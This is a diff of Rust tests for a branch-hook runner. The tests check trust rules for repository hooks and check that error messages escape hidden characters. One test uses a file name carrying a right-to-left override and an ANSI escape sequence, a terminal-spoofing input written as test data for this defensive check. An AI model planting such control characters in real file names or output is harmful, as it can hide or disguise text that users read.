+            recorded.layer_tiers.insert(scope, tier);
+            let hook = resolve_branch_hook(
+                HookKind::PreCreate,
+                None,
+                Some(&branch),
+                &recorded,
+                none,
+                &platform_shell,
+            )
+            .await
+            .expect("a trusted layer's hook needs no consent")
+            .expect("the hook is present");
+            assert!(!hook.untrusted, "{scope:?}");
+        }
+
+        // Consent does not replace the grant's refusal.
+        unsafe { std::env::set_var(MARKER, "1") };
+        let Err(refusal) = resolve_branch_hook(
+            HookKind::PreCreate,
+            None,
+            Some(&branch),
+            &unknown,
+            none,
+            &platform_shell,
+        )
+        .await
+        else {
+            panic!("a grant refuses a hook with no recorded origin");
+        };
+        assert!(
+            format!("{refusal:#}").contains("third_party_repo_hook_forbidden"),
+            "{refusal:#}"
         );
     }
 
@@ -4345,6 +4786,29 @@ mod tests {
             "hook output must reach the quoted path; got {contents:?}; log={}",
             log.display()
         );
+    }
+
+    /// The error for an interpreter that does not start hides no character.
+    #[test]
+    #[serial_test::parallel(env)]
+    fn the_error_of_an_interpreter_hides_no_character() {
+        use ah_config_types::command_execution::{CommandExecutionConfig, ShellSpec};
+        let temp = tempfile::tempdir().expect("tempdir");
+        let program = temp.path().join("none\u{202e}\u{1b}[2K");
+        let argv = vec![program.to_string_lossy().into_owned(), "-c".to_string()];
+        let shell = crate::config::command_shell(&CommandExecutionConfig::new(
+            Some(ShellSpec::Argv(argv)),
+            Default::default(),
+        ));
+        let hook = CommandHook::Shell("exit 0".to_string());
+        let ctx = BranchContext::before_allocation("branch-error", None);
+        let error = run_branch_hook("pre-create", &hook, temp.path(), &ctx, &shell)
+            .expect_err("no such interpreter");
+        // The context alone: the cause is the operating system's text.
+        let error = error.to_string();
+        assert!(error.contains(r"none\u202e\u001b[2K"), "{error:?}");
+        let hidden = |ch: char| ch == '\u{202e}' || ch == '\u{1b}';
+        assert!(!error.contains(hidden), "{error:?}");
     }
 
     /// The `AH_BRANCH_*` contract is exported to the hook regardless of which
